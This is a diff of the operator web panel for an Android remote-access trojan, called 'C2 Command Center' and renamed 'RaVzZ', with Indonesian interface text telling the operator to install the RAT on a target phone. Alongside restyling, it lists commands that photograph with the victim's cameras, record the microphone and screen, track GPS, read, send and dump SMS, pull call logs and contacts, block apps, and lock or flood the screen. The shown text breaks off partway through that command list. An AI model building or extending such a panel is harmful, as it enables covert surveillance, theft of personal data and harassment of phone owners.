@@ -3,168 +3,271 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
-<meta name="theme-color" content="#0a0a0f">
-<title>C2 Command Center</title>
+<meta name="theme-color" content="#1A0A0E">
+<title>RaVzZ</title>
 <script src="https://cdn.tailwindcss.com"></script>
 <script src="./config.js"></script>
 <style>
-  * { -webkit-tap-highlight-color: transparent; }
-  html, body { background: #0a0a0f; color: #e5e5e5; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; overscroll-behavior: none; }
-  .glass { background: rgba(20, 20, 30, 0.7); backdrop-filter: blur(14px); border: 1px solid rgba(255,255,255,0.08); }
-  .gradient-text { background: linear-gradient(135deg, #ff2d55, #ff9500); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
-  .btn-primary { background: linear-gradient(135deg, #ff2d55, #ff3b30); }
-  .btn-primary:active { transform: scale(0.97); }
-  .btn-secondary:active { background: rgba(255,255,255,0.14); transform: scale(0.97); }
-  .device-card:active { transform: scale(0.98); }
-  .console-line { font-family: 'SF Mono', Consolas, monospace; font-size: 11px; line-height: 1.5; }
-  .pulse-dot { width: 8px; height: 8px; border-radius: 50%; background: #10b981; box-shadow: 0 0 12px #10b981; animation: pulse 2s infinite; }
-  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.4; } }
-  .fade-in { animation: fadeIn 0.25s ease; }
+  * { -webkit-tap-highlight-color: transparent; box-sizing: border-box; }
+  html, body {
+    margin: 0; padding: 0;
+    background: #1A0A0E;
+    color: #F4E9EB;
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    overscroll-behavior: none;
+  }
+  .bg-burgundy { background: linear-gradient(180deg, #2A0B12 0%, #1A0A0E 45%, #120508 100%); }
+  .surface { background: rgba(58, 18, 27, 0.55); border: 1px solid rgba(255, 230, 235, 0.08); }
+  .surface-light { background: rgba(255, 240, 243, 0.04); border: 1px solid rgba(255, 230, 235, 0.06); }
+  .accent-red { background: linear-gradient(135deg, #D62839, #9B1B30); }
+  .accent-red:active { transform: scale(0.97); }
+  .btn-ghost { background: rgba(255, 240, 243, 0.05); border: 1px solid rgba(255, 230, 235, 0.1); }
+  .btn-ghost:active { background: rgba(255, 240, 243, 0.1); transform: scale(0.97); }
+  .card-press:active { transform: scale(0.985); }
+  .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+  .divider { height: 1px; background: rgba(255,230,235,0.07); }
+  .dot-online { width: 8px; height: 8px; border-radius: 50%; background: #34D399; box-shadow: 0 0 10px rgba(52,211,153,0.7); }
+  .dot-offline { width: 8px; height: 8px; border-radius: 50%; background: #6B4A52; }
+  .fade-in { animation: fadeIn 0.22s ease; }
   @keyframes fadeIn { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: translateY(0); } }
-  .slide-up { animation: slideUp 0.25s ease; }
+  .slide-up { animation: slideUp 0.24s cubic-bezier(0.2, 0.9, 0.3, 1); }
   @keyframes slideUp { from { transform: translateY(100%); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
-  .scrollbar-thin::-webkit-scrollbar { width: 4px; height: 4px; }
-  .scrollbar-thin::-webkit-scrollbar-thumb { background: rgba(255,255,255,0.15); border-radius: 2px; }
+  .scrollbar-thin::-webkit-scrollbar { width: 3px; height: 3px; }
+  .scrollbar-thin::-webkit-scrollbar-thumb { background: rgba(255,230,235,0.15); border-radius: 2px; }
   input, textarea, select { outline: none; }
-  input:focus, textarea:focus, select:focus { border-color: #ff2d55 !important; box-shadow: 0 0 0 3px rgba(255,45,85,0.15); }
-  .tab-active { background: linear-gradient(135deg, #ff2d55, #ff3b30); color: white; }
-  .tab-inactive { background: rgba(255,255,255,0.06); color: #888; }
-  .modal-backdrop { background: rgba(0,0,0,0.7); backdrop-filter: blur(6px); }
+  input:focus, textarea:focus, select:focus {
+    border-color: #D62839 !important;
+    box-shadow: 0 0 0 3px rgba(214,40,57,0.18);
+  }
   .cat-chip { transition: all 0.15s; }
   .cat-chip:active { transform: scale(0.95); }
-  .cat-chip.active { background: linear-gradient(135deg, #ff2d55, #ff3b30); color: white; border-color: transparent; }
+  .cat-chip.active { background: linear-gradient(135deg, #D62839, #9B1B30); color: #fff; border-color: transparent; }
+  .console-line { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; line-height: 1.55; }
+  .nav-item.active { color: #E6394A; }
+  .nav-item.active .nav-indicator { background: #E6394A; }
+  .badge-online { background: rgba(52,211,153,0.12); color: #34D399; border: 1px solid rgba(52,211,153,0.25); }
+  .badge-offline { background: rgba(255,255,255,0.05); color: #8A6A71; border: 1px solid rgba(255,255,255,0.08); }
 </style>
 </head>
-<body class="min-h-screen">
+<body class="min-h-screen bg-burgundy">
 
 <!-- LOADING -->
-<div id="loading" class="fixed inset-0 flex items-center justify-center z-50 bg-[#0a0a0f]">
+<div id="loading" class="fixed inset-0 z-50 flex items-center justify-center bg-[#1A0A0E]">
   <div class="text-center">
-    <div class="w-12 h-12 border-4 border-[#ff2d55] border-t-transparent rounded-full animate-spin mx-auto mb-4"></div>
-    <div class="text-sm text-gray-400">Menghubungkan...</div>
+    <div class="w-10 h-10 border-2 border-[#D62839] border-t-transparent rounded-full animate-spin mx-auto mb-3"></div>
+    <div class="text-xs tracking-widest uppercase text-[#9B737C]">Memuat RaVzZ</div>
   </div>
 </div>
 
-<!-- VIEW: DEVICE LIST -->
-<div id="view-list" class="hidden min-h-screen pb-20">
-  <header class="sticky top-0 z-40 glass">
-    <div class="px-5 py-4 flex items-center justify-between">
+<!-- ================= VIEW 1: DEVICES ================= -->
+<div id="view-list" class="hidden min-h-screen pb-24">
+  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+    <div class="px-5 pt-4 pb-3 flex items-center justify-between">
       <div>
-        <h1 class="text-xl font-bold gradient-text">Command Center</h1>
-        <p class="text-xs text-gray-500 mt-0.5">Firebase Realtime</p>
+        <h1 class="text-xl font-bold tracking-tight text-white">RaVzZ</h1>
+        <p class="text-[11px] text-[#9B737C] mt-0.5">Command Center</p>
       </div>
-      <div class="flex items-center gap-2">
-        <span class="pulse-dot"></span>
-        <span class="text-xs text-emerald-400 font-medium">LIVE</span>
+      <div class="flex items-center gap-2 px-2.5 py-1 rounded-full badge-online text-[10px] font-medium">
+        <span class="dot-online"></span>LIVE
       </div>
-    </div>
-  </header>
-
-  <main class="px-4 py-5 max-w-2xl mx-auto">
-    <div class="mb-4 flex items-center justify-between">
-      <h2 class="text-sm font-semibold text-gray-400 uppercase tracking-wider">Device Terhubung</h2>
-      <button id="btn-refresh-list" class="text-xs text-[#ff2d55] font-medium">↻ Refresh</button>
-    </div>
-    <div id="device-list" class="space-y-3"></div>
-    <div id="empty-devices" class="hidden text-center py-16">
-      <div class="text-5xl mb-3">📱</div>
-      <p class="text-gray-400 text-sm">Belum ada device terhubung</p>
-      <p class="text-gray-600 text-xs mt-1">Install RAT di HP target, tunggu 5 detik</p>
-    </div>
-  </main>
-
-  <!-- BOTTOM NAV (list) -->
-  <nav class="fixed bottom-0 left-0 right-0 z-40 glass border-t border-white/10">
-    <div class="max-w-2xl mx-auto grid grid-cols-2">
-      <div class="py-3 text-center text-[#ff2d55]">
-        <div class="text-lg">📱</div>
-        <div class="text-[10px] font-medium mt-0.5">Device</div>
-      </div>
-      <div class="py-3 text-center text-gray-500">
-        <div class="text-lg">ℹ️</div>
-        <div class="text-[10px] font-medium mt-0.5">Info</div>
-      </div>
-    </div>
-  </nav>
-</div>
-
-<!-- VIEW: DEVICE CONTROL -->
-<div id="view-control" class="hidden min-h-screen pb-24">
-  <header class="sticky top-0 z-40 glass">
-    <div class="px-4 py-3 flex items-center gap-3">
-      <button id="btn-back" class="w-9 h-9 rounded-full btn-secondary flex items-center justify-center text-lg">←</button>
-      <div class="flex-1 min-w-0">
-        <h2 id="device-title" class="text-base font-semibold truncate">—</h2>
-        <p id="device-subtitle" class="text-xs text-gray-500 truncate font-mono">—</p>
-      </div>
-      <div class="pulse-dot"></div>
     </div>
   </header>
 
   <main class="px-4 py-4 max-w-2xl mx-auto">
+    <div class="flex items-center justify-between mb-3 px-1">
+      <h2 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Device Terhubung</h2>
+      <button id="btn-refresh-list" class="text-xs text-[#E6394A] font-medium">Refresh</button>
+    </div>
+    <div id="device-list" class="space-y-2.5"></div>
+    <div id="empty-devices" class="hidden text-center py-20">
+      <div class="w-14 h-14 rounded-2xl surface mx-auto mb-3 flex items-center justify-center text-[#9B737C] font-bold">D</div>
+      <p class="text-sm text-[#C9AFB4]">Belum ada device terhubung</p>
+      <p class="text-xs text-[#7A5A61] mt-1">Install RAT di HP target, tunggu 5 detik</p>
+    </div>
+  </main>
+</div>
 
-    <!-- STATUS GRID -->
+<!-- ================= VIEW 2: DEVICE CONTROL ================= -->
+<div id="view-control" class="hidden min-h-screen pb-28">
+  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+    <div class="px-4 py-3 flex items-center gap-3">
+      <button id="btn-back" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-white">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+      </button>
+      <div class="flex-1 min-w-0">
+        <h2 id="device-title" class="text-base font-semibold text-white truncate">—</h2>
+        <p id="device-subtitle" class="text-[11px] text-[#9B737C] font-mono truncate">—</p>
+      </div>
+      <span class="dot-online"></span>
+    </div>
+  </header>
+
+  <main class="px-4 py-4 max-w-2xl mx-auto">
+    <!-- STATUS -->
     <div class="grid grid-cols-3 gap-2 mb-4">
-      <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Baterai</div>
-        <div id="st-battery" class="text-lg font-bold text-white">—</div>
+      <div class="surface rounded-2xl p-3 text-center">
+        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Baterai</div>
+        <div id="st-battery" class="text-base font-bold text-white">—</div>
       </div>
-      <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Layar</div>
-        <div id="st-screen" class="text-lg font-bold text-white">—</div>
+      <div class="surface rounded-2xl p-3 text-center">
+        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Layar</div>
+        <div id="st-screen" class="text-base font-bold text-white">—</div>
       </div>
-      <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Jaringan</div>
+      <div class="surface rounded-2xl p-3 text-center">
+        <div class="text-[10px] text-[#9B737C] uppercase tracking-wider mb-1">Jaringan</div>
         <div id="st-network" class="text-sm font-bold text-white">—</div>
       </div>
     </div>
 
     <!-- CATEGORY CHIPS -->
     <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="cat-chips">
-      <button data-cat="all" class="cat-chip active flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Semua</button>
-      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Layar</button>
-      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Audio</button>
-      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Spy</button>
-      <button data-cat="app" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Aplikasi</button>
-      <button data-cat="system" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Sistem</button>
-      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Kunci</button>
+      <button data-cat="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Semua</button>
+      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Layar</button>
+      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Audio</button>
+      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Spy</button>
+      <button data-cat="app" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Aplikasi</button>
+      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Kunci</button>
+      <button data-cat="system" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Sistem</button>
     </div>
 
     <!-- COMMAND GRID -->
-    <div id="cmd-grid" class="grid grid-cols-2 gap-2 mb-4"></div>
+    <div id="cmd-grid" class="grid grid-cols-2 gap-2.5 mb-5"></div>
+
+    <!-- MEDIA GALERI (foto / video hasil) -->
+    <div class="mb-5">
+      <div class="flex items-center justify-between mb-2 px-1">
+        <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Galeri Hasil</h3>
+        <button id="btn-refresh-media" class="text-xs text-[#E6394A]">Muat Ulang</button>
+      </div>
+      <div id="media-grid" class="grid grid-cols-3 gap-2">
+        <div class="col-span-3 text-center text-xs text-[#7A5A61] py-6 surface-light rounded-2xl">Belum ada foto atau video</div>
+      </div>
+    </div>
 
     <!-- CONSOLE -->
-    <div class="mb-4">
+    <div>
       <div class="flex items-center justify-between mb-2 px-1">
-        <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider">Console</h3>
-        <button id="btn-clear-console" class="text-xs text-gray-500">Clear</button>
+        <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Console</h3>
+        <button id="btn-clear-console" class="text-xs text-[#9B737C]">Bersihkan</button>
       </div>
-      <div id="console" class="glass rounded-2xl p-3 h-64 overflow-y-auto scrollbar-thin">
-        <div class="console-line text-gray-500">— belum ada command —</div>
+      <div id="console" class="surface rounded-2xl p-3 h-56 overflow-y-auto scrollbar-thin">
+        <div class="console-line text-[#7A5A61]">Belum ada aktivitas</div>
       </div>
     </div>
   </main>
 </div>
 
-<!-- MODAL INPUT -->
-<div id="modal-backdrop" class="hidden fixed inset-0 z-50 modal-backdrop flex items-end sm:items-center justify-center">
-  <div id="modal-content" class="glass rounded-t-3xl sm:rounded-3xl w-full max-w-md slide-up">
-    <div class="px-5 py-4 border-b border-white/10">
+<!-- ================= VIEW 3: PROFIL ================= -->
+<div id="view-profile" class="hidden min-h-screen pb-24">
+  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+    <div class="px-5 py-4">
+      <h1 class="text-lg font-bold text-white">Profil Operator</h1>
+      <p class="text-[11px] text-[#9B737C] mt-0.5">Konfigurasi C2 & Database</p>
+    </div>
+  </header>
+  <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
+    <div class="surface rounded-2xl p-4">
+      <div class="flex items-center gap-3 mb-4">
+        <div class="w-12 h-12 rounded-2xl accent-red flex items-center justify-center text-white font-bold text-lg">R</div>
+        <div>
+          <div class="text-sm font-semibold text-white">RaVzZ Operator</div>
+          <div class="text-xs text-[#9B737C]">Local session</div>
+        </div>
+      </div>
+      <div class="divider mb-3"></div>
+      <div class="space-y-2 text-xs">
+        <div class="flex justify-between"><span class="text-[#9B737C]">Endpoint</span><span id="pf-url" class="font-mono text-white truncate max-w-[60%] text-right">—</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Auth Mode</span><span id="pf-auth" class="text-white">—</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Polling</span><span class="text-white">2 detik</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v3.0</span></div>
+      </div>
+    </div>
+
+    <div class="surface rounded-2xl p-4">
+      <div class="text-xs font-semibold text-white mb-2">Pengaturan Tampilan</div>
+      <div class="space-y-2">
+        <label class="flex items-center justify-between text-xs text-[#D9BFC4]">
+          <span>Warna tema</span>
+          <span class="font-mono text-[#E6394A]">Burgundy</span>
+        </label>
+        <label class="flex items-center justify-between text-xs text-[#D9BFC4]">
+          <span>Ikonografi</span>
+          <span class="font-mono text-white">Minimal / No Emoji</span>
+        </label>
+      </div>
+    </div>
+  </main>
+</div>
+
+<!-- ================= VIEW 4: CEK KONEKSI ================= -->
+<div id="view-conn" class="hidden min-h-screen pb-24">
+  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+    <div class="px-5 py-4">
+      <h1 class="text-lg font-bold text-white">Cek Koneksi</h1>
+      <p class="text-[11px] text-[#9B737C] mt-0.5">Monitoring realtime HP target & C2</p>
+    </div>
+  </header>
+  <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
+    <div class="surface rounded-2xl p-4">
+      <div class="flex items-center justify-between mb-3">
+        <span class="text-xs font-semibold text-white">Status Firebase</span>
+        <span id="conn-fb-badge" class="px-2 py-0.5 rounded-full text-[10px] badge-online">MENGHUBUNGKAN</span>
+      </div>
+      <div class="space-y-2 text-xs">
+        <div class="flex justify-between"><span class="text-[#9B737C]">Ping C2</span><span id="conn-ping" class="text-white font-mono">—</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Total Device</span><span id="conn-total" class="text-white font-mono">0</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Online</span><span id="conn-online" class="text-emerald-400 font-mono">0</span></div>
+        <div class="flex justify-between"><span class="text-[#9B737C]">Offline</span><span id="conn-offline" class="text-[#9B737C] font-mono">0</span></div>
+      </div>
+      <button id="btn-test-conn" class="w-full mt-4 accent-red py-2.5 rounded-xl text-xs font-semibold text-white">Tes Koneksi Sekarang</button>
+    </div>
+    <div class="surface rounded-2xl p-4">
+      <div class="text-xs font-semibold text-white mb-3">Daftar Device Aktif</div>
+      <div id="conn-list" class="space-y-2 text-xs">
+        <div class="text-center text-[#7A5A61] py-3">Belum ada data</div>
+      </div>
+    </div>
+  </main>
+</div>
+
+<!-- ================= BOTTOM NAV (3 TAB) ================= -->
+<nav class="fixed bottom-0 left-0 right-0 z-40 bg-[#140609]/95 backdrop-blur-xl border-t border-white/5">
+  <div class="max-w-2xl mx-auto grid grid-cols-3">
+    <button data-nav="list" class="nav-item active py-2.5 flex flex-col items-center relative text-[#8A6A71]">
+      <span class="nav-indicator absolute top-0 w-8 h-0.5 rounded-b bg-[#E6394A]"></span>
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
+      <span class="text-[10px] font-medium mt-1">Device</span>
+    </button>
+    <button data-nav="profile" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
+      <span class="nav-indicator absolute top-0 w-0 h-0.5 rounded-b bg-[#E6394A]"></span>
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+      <span class="text-[10px] font-medium mt-1">Profil</span>
+    </button>
+    <button data-nav="conn" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
+      <span class="nav-indicator absolute top-0 w-0 h-0.5 rounded-b bg-[#E6394A]"></span>
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg>
+      <span class="text-[10px] font-medium mt-1">Cek Koneksi</span>
+    </button>
+  </div>
+</nav>
+
+<!-- ================= MODAL ================= -->
+<div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-end sm:items-center justify-center bg-black/75 backdrop-blur-sm">
+  <div class="w-full max-w-md surface rounded-t-3xl sm:rounded-3xl slide-up max-h-[90vh] flex flex-col">
+    <div class="px-5 py-4 border-b border-white/5">
       <h3 id="modal-title" class="text-base font-semibold text-white">Command</h3>
-      <p id="modal-desc" class="text-xs text-gray-500 mt-1">—</p>
+      <p id="modal-desc" class="text-xs text-[#9B737C] mt-0.5">—</p>
     </div>
-    <div class="px-5 py-4 space-y-3 max-h-[60vh] overflow-y-auto scrollbar-thin">
-      <div id="modal-fields"></div>
-    </div>
-    <div class="px-5 py-4 flex gap-2 border-t border-white/10">
-      <button id="modal-cancel" class="flex-1 btn-secondary py-2.5 rounded-xl text-sm font-medium text-gray-300">Batal</button>
-      <button id="modal-send" class="flex-1 btn-primary py-2.5 rounded-xl text-sm font-semibold text-white">Kirim</button>
+    <div class="px-5 py-4 overflow-y-auto scrollbar-thin flex-1" id="modal-fields"></div>
+    <div class="px-5 py-4 border-t border-white/5 flex gap-2">
+      <button id="modal-cancel" class="flex-1 btn-ghost py-2.5 rounded-xl text-sm font-medium text-[#D9BFC4]">Batal</button>
+      <button id="modal-send" class="flex-1 accent-red py-2.5 rounded-xl text-sm font-semibold text-white">Kirim</button>
     </div>
   </div>
 </div>
 
 <!-- TOAST -->
-<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm hidden z-50"></div>
+<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 surface px-4 py-2 rounded-full text-xs hidden z-[60]"></div>
 
 <script>
 const CFG = window.C2_CONFIG;
@@ -174,113 +277,115 @@ let consoleLines = [];
 let pollTimer = null;
 let activeCategory = 'all';
 let activeModal = null;
+let mediaItems = [];
 
-// === Command registry: tanpa slash, dengan input spec ===
+// ================= COMMAND REGISTRY (TANPA EMOJI) =================
 const COMMANDS = [
-  // === SCREEN ===
-  { id: 'tts', cat: 'audio', label: 'TTS', desc: 'HP ngomong teks', icon: '🗣️', cmd: '/tts', fields: [
-    { key: 'text', label: 'Teks', type: 'text', placeholder: 'halo apa kabar', required: true }
+  // === AUDIO ===
+  { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
+    { key: 'text', label: 'Teks', type: 'text', placeholder: 'Halo apa kabar', required: true }
   ]},
-  { id: 'vol', cat: 'audio', label: 'Volume', desc: 'Atur volume 0-100', icon: '🔊', cmd: '/vol', fields: [
+  { id: 'vol', cat: 'audio', label: 'Volume', desc: 'Atur volume 0-100%', cmd: '/vol', fields: [
     { key: 'pct', label: 'Volume (%)', type: 'number', min: 0, max: 100, default: 100, required: true }
   ]},
-  { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', icon: '🎙️', cmd: '/voice', fields: [
+  { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', cmd: '/voice', fields: [
     { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
   ]},
-  { id: 'blank', cat: 'screen', label: 'Blank', desc: 'Layar kedip hitam putih', icon: '💡', cmd: '/blank', fields: [
+
+  // === LAYAR ===
+  { id: 'blank', cat: 'screen', label: 'Blank', desc: 'Layar kedip hitam putih', cmd: '/blank', fields: [
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'virus', cat: 'screen', label: 'Virus', desc: 'Popup + foto random massal', icon: '☣️', cmd: '/virus', fields: [
+  { id: 'virus', cat: 'screen', label: 'Virus', desc: 'Popup dan foto random massal', cmd: '/virus', fields: [
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'weburl', cat: 'screen', label: 'Web Lock', desc: 'Kunci layar dengan URL', icon: '🌐', cmd: '/weburl', fields: [
+  { id: 'weburl', cat: 'screen', label: 'Web Lock', desc: 'Kunci layar dengan URL', cmd: '/weburl', fields: [
     { key: 'url', label: 'URL', type: 'url', placeholder: 'https://...', required: true },
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'videolock', cat: 'screen', label: 'Video Lock', desc: 'Kunci layar dengan video', icon: '🎬', cmd: '/videolock', fields: [
-    { key: 'url', label: 'URL Video', type: 'url', placeholder: 'https://...', required: true },
+  { id: 'videolock', cat: 'screen', label: 'Video Lock', desc: 'Kunci layar dengan video upload', cmd: '/videolock', upload: 'video', fields: [
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
-  { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Munculin popup di tengah', icon: '💬', cmd: '/chat', fields: [
-    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'halo', required: true }
-  ]},
-  { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', icon: '📷', cmd: '/ss', fields: [] },
-  { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar (max 30d)', icon: '🎥', cmd: '/rec', fields: [
-    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
+  { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Tampilkan pesan di layar', cmd: '/chat', fields: [
+    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Pesan admin', required: true }
   ]},
 
   // === SPY ===
-  { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan+belakang', icon: '📸', cmd: '/cam', fields: [] },
-  { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS (start/stop)', icon: '📍', cmd: '/location', fields: [
+  { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan dan belakang', cmd: '/cam', fields: [] },
+  { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', cmd: '/ss', fields: [] },
+  { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar maks 30 detik', cmd: '/rec', fields: [
+    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
+  ]},
+  { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS start/stop', cmd: '/location', fields: [
     { key: 'act', label: 'Aksi', type: 'select', options: [
       { v: 'start', l: 'Start tracking' }, { v: 'stop', l: 'Stop tracking' }
     ], default: 'start', required: true }
   ]},
-  { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat app dibuka', icon: '📜', cmd: '/history', fields: [] },
-  { id: 'sms', cat: 'spy', label: 'Baca SMS', desc: 'Lihat SMS terakhir', icon: '📩', cmd: '/sms', fields: [
+  { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat aplikasi dibuka', cmd: '/history', fields: [] },
+  { id: 'sms', cat: 'spy', label: 'SMS', desc: 'Baca atau kirim SMS', cmd: '/sms', fields: [
     { key: 'sub', label: 'Subcommand', type: 'select', options: [
-      { v: 'read', l: 'Read' }, { v: 'send', l: 'Send' }
+      { v: 'read', l: 'Baca' }, { v: 'send', l: 'Kirim' }
     ], default: 'read', required: true },
-    { key: 'rest', label: 'Nomor & teks (khusus Send)', type: 'text', placeholder: '08123xxx pesan teks', required: false }
+    { key: 'rest', label: 'Nomor dan teks (khusus Kirim)', type: 'text', placeholder: '08123xxx pesan', required: false }
   ]},
-  { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', icon: '📦', cmd: '/smsdump', fields: [] },
-  { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', icon: '📞', cmd: '/calls', fields: [] },
-  { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT+PDF', icon: '📇', cmd: '/contactsdump', fields: [] },
+  { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', cmd: '/smsdump', fields: [] },
+  { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', cmd: '/calls', fields: [] },
+  { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT dan PDF', cmd: '/contactsdump', fields: [] },
 
-  // === APP ===
-  { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua APK terinstall', icon: '📱', cmd: '/apps', fields: [] },
-  { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', icon: '🔒', cmd: '/lock', fields: [
+  // === APLIKASI ===
+  { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua aplikasi terinstall', cmd: '/apps', fields: [] },
+  { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', cmd: '/lock', fields: [
     { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
   ]},
-  { id: 'unlock', cat: 'app', label: 'Unlock App', desc: 'Buka blokir aplikasi', icon: '🔓', cmd: '/unlock', fields: [
